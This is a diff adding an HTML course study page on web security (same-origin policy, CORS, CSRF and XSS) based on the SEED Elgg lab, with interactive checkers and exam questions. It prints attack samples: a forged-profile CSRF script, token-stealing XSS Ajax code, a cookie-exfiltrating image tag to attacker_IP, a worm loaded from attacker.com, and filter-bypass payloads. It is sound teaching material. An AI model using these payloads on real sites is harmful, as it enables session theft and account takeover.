@@ -1,0 +1,173 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Web security · Network Security</title>
+<link rel="stylesheet" href="assets/css/style.css">
+<script>try{var t=JSON.parse(localStorage.getItem("nsec.theme"));if(t==="dark"||t==="light")document.documentElement.setAttribute("data-theme",t)}catch(e){}</script>
+</head>
+<body data-page="web">
+<main><div class="page-grid"><nav class="toc"></nav><article class="content">
+
+<h1>Web security: SOP, CORS, CSRF, XSS</h1>
+<p class="lead">L9 Web security 1 (SOP, CORS, CSRF) · L10 Web security 2 (XSS). Many L10 slides are screenshots of the SEED Elgg lab; the code here follows that lab.</p>
+<div class="meta-row" data-progress></div>
+<div data-practice="web"></div>
+
+<h2>Same-origin policy</h2>
+<ul>
+<li>The <b>SOP</b> (Same-Origin Policy) is enforced by the <b>browser</b>: a script from one origin may not <b>read</b> data from another origin (another frame's page, an Ajax response).</li>
+<li><b>Origin = scheme + host + port.</b> All three must match.</li>
+<li><code>document.domain = "example.com"</code> lets a page relax its origin to a <b>superdomain</b> of itself (not to an arbitrary domain). Both pages must set it, and the scheme must still match. Deprecated.</li>
+</ul>
+<div class="table-wrap"><table>
+<tr><th>Compared with <code>http://normal-website.com/example/</code></th><th>Same origin?</th></tr>
+<tr><td><code>http://normal-website.com/example2/</code></td><td>Yes: same scheme, host and port; the path doesn't matter</td></tr>
+<tr><td><code>https://normal-website.com/example/</code></td><td>No: different scheme (and port 443)</td></tr>
+<tr><td><code>http://en.normal-website.com/example/</code></td><td>No: different host</td></tr>
+<tr><td><code>http://www.normal-website.com/example/</code></td><td>No: different host</td></tr>
+<tr><td><code>http://normal-website.com:8080/example/</code></td><td>No: different port (old Internet Explorer ignored the port)</td></tr>
+</table></div>
+<div class="lab" id="lab-sop">
+  <div class="lab-title">Same-origin checker</div>
+  <div class="controls">
+    <label>Page URL<input type="text" id="o-a" value="http://normal-website.com/example/" style="width:300px"></label>
+    <label>Target URL<input type="text" id="o-b" value="http://normal-website.com:8080/example/" style="width:300px"></label>
+  </div>
+  <div class="output" id="o-out"></div>
+</div>
+
+<h2>CORS</h2>
+<ul>
+<li><b>CORS</b> (Cross-Origin Resource Sharing): the <b>server</b> uses HTTP headers to tell the browser which other origins may read its responses. It relaxes the SOP, it does not tighten it.</li>
+<li><b>Simple request</b>: method GET, POST or HEAD; only standard headers; Content-Type one of <code>application/x-www-form-urlencoded</code>, <code>multipart/form-data</code>, <code>text/plain</code>. The browser sends it with an <code>Origin</code> header; the response is readable only if it carries a matching <code>Access-Control-Allow-Origin</code>.</li>
+<li><b>Preflighted request</b>: anything else (PUT, a custom header, JSON body). The browser first sends an <b>OPTIONS</b> request asking permission; only if the server agrees does it send the real request.</li>
+<li><b>Credentialed request</b> (with cookies): the browser ignores the response unless the server also says <code>Access-Control-Allow-Credentials: true</code> (and then <code>*</code> is not allowed as the origin).</li>
+<li>Cross-origin <b>writes</b> (links, redirects, form submissions) and <b>embedding</b> (<code>&lt;img&gt;</code>, <code>&lt;script&gt;</code>, CSS, fonts) were always allowed. SOP and CORS govern <b>reading</b>.</li>
+</ul>
+<pre>GET /data HTTP/1.1                     Origin: https://foo.example
+→ Access-Control-Allow-Origin: https://foo.example      (or *, but not * with credentials)
+OPTIONS /data HTTP/1.1                 Access-Control-Request-Method: PUT
+                                       Access-Control-Request-Headers: X-PINGOTHER
+→ Access-Control-Allow-Methods: POST, GET, OPTIONS
+→ Access-Control-Allow-Headers: X-PINGOTHER · Access-Control-Max-Age: 86400</pre>
+<div class="lab" id="lab-cors">
+  <div class="lab-title">CORS: what does the browser do?</div>
+  <div class="controls">
+    <label>Method<select id="c-m"><option>GET</option><option>POST</option><option>HEAD</option><option>PUT</option><option>DELETE</option></select></label>
+    <label>Content-Type<select id="c-ct"><option>text/plain</option><option>application/x-www-form-urlencoded</option><option>multipart/form-data</option><option>application/json</option></select></label>
+    <label class="inline"><input type="checkbox" id="c-hdr"> custom header (X-PINGOTHER)</label>
+    <label class="inline"><input type="checkbox" id="c-cred"> with cookies</label>
+  </div>
+  <div class="controls">
+    <label>Server's Allow-Origin<select id="c-ao"><option value="none">(no CORS headers)</option><option value="exact" selected>https://foo.example</option><option value="star">*</option><option value="other">https://other.example</option></select></label>
+    <label class="inline"><input type="checkbox" id="c-ac"> Allow-Credentials: true</label>
+    <label class="inline"><input type="checkbox" id="c-pre" checked> server answers OPTIONS with this method/header</label>
+  </div>
+  <div class="output" id="c-out"></div>
+</div>
+
+<h2>Cookies and cross-site requests</h2>
+<ul>
+<li>Cookies give HTTP a session (login), personalisation and tracking. Attributes: <code>Secure</code> (sent over HTTPS only), <code>SameSite</code>, and <span class="badge-extra">Extra</span> <code>HttpOnly</code> (JavaScript can't read it, which limits cookie theft by XSS).</li>
+<li><b>Same-site request</b>: a page sends a request back to its own site. <b>Cross-site request</b>: a page sends a request to a different site (e.g. a page with a Facebook link).</li>
+<li>The browser attaches a site's cookies to <b>every</b> request to that site, same-site or cross-site, so the <b>server can't tell them apart</b>. This is the root of CSRF.</li>
+</ul>
+
+<h2>CSRF</h2>
+<ul>
+<li><b>CSRF</b> (Cross-Site Request Forgery): the victim has an active session on the target site and visits the attacker's page. That page makes the victim's browser send a request to the target; the browser attaches the victim's cookies, so the server performs the action as the victim.</li>
+<li><b>GET</b> attack: put the request in a tag that loads automatically, e.g. <code>&lt;img src="http://www.bank32.com/transfer.php?to=3220&amp;amount=500" width="1" height="1"&gt;</code> or an <code>&lt;iframe&gt;</code>.</li>
+<li><b>POST</b> attack: JavaScript on the attacker's page builds a hidden form with the fields and submits it when the page loads.</li>
+<li>Elgg lab: <b>add friend</b> (GET <code>/action/friends/add?friend=42</code>, Samy's GUID, via an img tag); <b>edit profile</b> (POST to <code>/action/profile/edit</code> with the description "SAMY is MY HERO", access level 2 = public, and the victim's GUID found in the page source).</li>
+</ul>
+<pre>&lt;script&gt;
+function forge_post() {
+  var f = document.createElement("form");
+  f.action = "http://www.csrflabelgg.com/action/profile/edit"; f.method = "post";
+  f.innerHTML = "&lt;input type='hidden' name='name' value='Alice'&gt;" +
+                "&lt;input type='hidden' name='briefdescription' value='SAMY is MY HERO'&gt;" +
+                "&lt;input type='hidden' name='accesslevel[briefdescription]' value='2'&gt;" +
+                "&lt;input type='hidden' name='guid' value='42'&gt;";
+  document.body.appendChild(f); f.submit();
+}
+window.onload = function () { forge_post(); }
+&lt;/script&gt;</pre>
+<h3 class="toc-item">CSRF countermeasures</h3>
+<ul>
+<li><b>Referer header</b> (the browser's help): says which page made the request, so the server can check it came from its own pages. But it leaks browsing history, so it is often stripped: unreliable.</li>
+<li><b>SameSite cookies</b> (the browser's help): the server marks a cookie <code>SameSite=Strict</code> (<b>never</b> sent with cross-site requests) or <code>Lax</code> (sent with some cross-site requests: <span class="badge-extra">Extra</span> top-level navigations such as clicking a link with GET, but not embedded or POST requests).</li>
+<li><b>Secret token</b> (the server helps itself): the server embeds a random value in each page and form; requests must include it. A page from another origin <b>can't read</b> the target's pages (SOP), so it can't learn the token. Elgg uses <code>__elgg_ts</code> (timestamp) and <code>__elgg_token</code> = MD5(site secret, timestamp, user session ID, random session string), stored in JavaScript variables and hidden form fields.</li>
+</ul>
+<div class="lab" id="lab-csrf">
+  <div class="lab-title">Does the forged request work?</div>
+  <div class="controls">
+    <label>Attacker's page uses<select id="f-how"><option value="img">&lt;img src&gt; (GET, embedded)</option><option value="link">link the victim clicks (top-level GET)</option><option value="form">auto-submitted form (POST)</option><option value="xss">script injected into the target site (XSS)</option></select></label>
+    <label>Session cookie SameSite<select id="f-ss"><option value="none">None / not set</option><option value="lax">Lax</option><option value="strict">Strict</option></select></label>
+    <label class="inline"><input type="checkbox" id="f-tok"> server requires a secret token</label>
+    <label class="inline"><input type="checkbox" id="f-ref"> server checks Referer</label>
+  </div>
+  <div class="output" id="f-out"></div>
+</div>
+<div class="callout exam"><span class="label">Slide Q&amp;A</span>
+<b>Can SOP or CORS prevent CSRF?</b> No. Cross-site requests and form submissions are still sent; SOP only stops the attacker <b>reading</b> the response, but the state change already happened.<br>
+<b>Does HTTPS help?</b> No: the forged request goes to the real server over a valid HTTPS connection.<br>
+<b>A request from a Facebook iframe embedded in example.com</b> is same-site for Facebook: it comes from Facebook's own page.</div>
+
+<h2>XSS</h2>
+<ul>
+<li><b>XSS</b> (Cross-Site Scripting): the attacker injects code into the <b>target website</b>, which delivers it to the victim's browser. Code that comes from a website is trusted as that website's own, so it can <b>read and change the page</b>, <b>read the site's cookies</b>, and <b>send requests as the user</b>: anything the user can do in the session.</li>
+<li>Difference from CSRF: in CSRF the attacker's page sends requests blindly; in XSS the malicious code is propagated <b>through the server</b> and runs inside the site's origin, so it can also <b>read the CSRF token</b> and bypass that defence.</li>
+</ul>
+<div class="table-wrap"><table>
+<tr><th></th><th>Reflected (non-persistent) XSS</th><th>Stored (persistent) XSS</th></tr>
+<tr><td>Where the payload lives</td><td>in the request (e.g. a URL parameter) and is echoed back at once (a search results page)</td><td>saved on the server (profile, blog post, forum message) and served to every viewer</td></tr>
+<tr><td>How victims are hit</td><td>attacker must trick each victim into clicking a crafted link</td><td>anyone who views the page; no click needed; can self-propagate</td></tr>
+<tr><td>Example</td><td><code>search?q=&lt;script&gt;…&lt;/script&gt;</code></td><td><b>Samy worm</b> (MySpace 2005, 1 million users in 20 hours)</td></tr>
+</table></div>
+<ul>
+<li><b>Damage</b>: show cookies with <code>&lt;script&gt;alert(document.cookie)&lt;/script&gt;</code>; <b>steal</b> them with an image request: <code>&lt;img src=http://attacker_IP:5555?c=…document.cookie…&gt;</code> (the browser sends a GET to the attacker).</li>
+<li><b>Befriend others</b> (Elgg): read the token from <code>elgg.security.token.__elgg_ts</code> / <code>__elgg_token</code>, build the add-friend URL and send it with Ajax (XMLHttpRequest). Put the code in the attacker's profile; everyone who views it adds the attacker.</li>
+<li><b>Change other people's profiles</b>: capture the edit-profile POST with an HTTP header tool, rebuild it in Ajax with the victim's GUID <code>elgg.session.user.guid</code>, and skip the attacker's own GUID so his profile isn't overwritten.</li>
+</ul>
+<pre>&lt;script type="text/javascript"&gt;
+window.onload = function () {
+  var ts    = "&amp;__elgg_ts="    + elgg.security.token.__elgg_ts;
+  var token = "&amp;__elgg_token=" + elgg.security.token.__elgg_token;
+  var url = "http://www.xsslabelgg.com/action/friends/add?friend=47" + ts + token;
+  var Ajax = new XMLHttpRequest(); Ajax.open("GET", url, true); Ajax.send();
+}
+// edit profile: POST "__elgg_token=…&amp;__elgg_ts=…&amp;description=SAMY is MY HERO&amp;guid=" + elgg.session.user.guid
+// if (elgg.session.user.guid != samyGuid) { … }   ← don't attack the attacker's own profile
+&lt;/script&gt;</pre>
+<h3 class="toc-item">Self-propagating worm</h3>
+<ul>
+<li><b>DOM approach</b>: the code reads its own text from the page (<code>document.getElementById("worm").innerHTML</code>), URL-encodes it, and includes it in the forged profile update, so every infected profile carries the full worm.</li>
+<li><b>Link approach</b>: the profile just contains <code>&lt;script type="text/javascript" src="http://attacker.com/xss_worm.js"&gt;&lt;/script&gt;</code>, and the code adds the same tag to the victim's profile.</li>
+</ul>
+<h3 class="toc-item">XSS countermeasures</h3>
+<ul>
+<li><b>Filter</b>: remove code from user input. Hard: there are many ways to embed JavaScript besides <code>&lt;script&gt;</code> (event attributes, URLs, CSS). Use a vetted library (e.g. jsoup; Elgg uses the HTMLawed plugin).</li>
+<li><b>Encode</b>: replace HTML special characters with entities (<code>&lt;</code> → <code>&amp;lt;</code>), so the browser displays the code as text instead of running it (Elgg also uses PHP's <code>htmlspecialchars</code>).</li>
+<li><b>CSP</b> (Content Security Policy): the root problem is that HTML mixes data and code. CSP is a response header that tells the browser to run code only from allowed sources and <b>no inline code</b>: <code>Content-Security-Policy: script-src 'self' example.com</code>. To allow a specific inline script, give it a nonce (<code>script-src 'nonce-xyz'</code> with <code>&lt;script nonce="xyz"&gt;</code>) or list its hash.</li>
+</ul>
+<div class="lab" id="lab-xss">
+  <div class="lab-title">What the browser would do with a profile field</div>
+  <p class="small muted">Nothing here is executed: the lab only shows the HTML the server would send and whether a browser would run code from it.</p>
+  <div class="controls">
+    <label>Profile text<input type="text" id="x-in" value="Hi! &lt;script&gt;alert(document.cookie)&lt;/script&gt;" style="width:380px"></label>
+    <label>Server defence<select id="x-def"><option value="none">none</option><option value="filter">naive filter (delete &lt;script&gt; tags once)</option><option value="encode">HTML-encode output</option><option value="csp">CSP script-src 'self' (no inline)</option></select></label>
+    <label>Presets<select id="x-pre"><option value="">pick one…</option><option>&lt;script&gt;alert(document.cookie)&lt;/script&gt;</option><option>&lt;img src=x onerror="alert(1)"&gt;</option><option>&lt;scr&lt;script&gt;ipt&gt;alert(1)&lt;/scr&lt;/script&gt;ipt&gt;</option><option>&lt;script src="http://attacker.com/xss_worm.js"&gt;&lt;/script&gt;</option><option>I like &lt;b&gt;bold&lt;/b&gt; text</option></select></label>
+  </div>
+  <div class="output" id="x-out"></div>
+</div>
+<div class="callout exam"><span class="label">Sample questions</span>
+<b>A forum doesn't filter or sanitise user input: which attacks?</b> <b>XSS</b> (stored). CSRF, TCP hijacking and CORS have nothing to do with input filtering.<br>
+<b>Reflected vs stored XSS, and the Samy worm?</b> Reflected: the input is echoed straight back, so the attacker must trick each user into clicking a malicious link (non-persistent). Stored: the script is saved on the server and runs for everyone who views the page (persistent, more stable). Samy is <b>stored</b> XSS: the payload lived in Samy's MySpace profile and copied itself into each viewer's profile.</div>
+
+</article></div></main>
+<script src="assets/js/core.js"></script>
+<script src="assets/js/labs/web.js"></script>
+</body>
+</html>
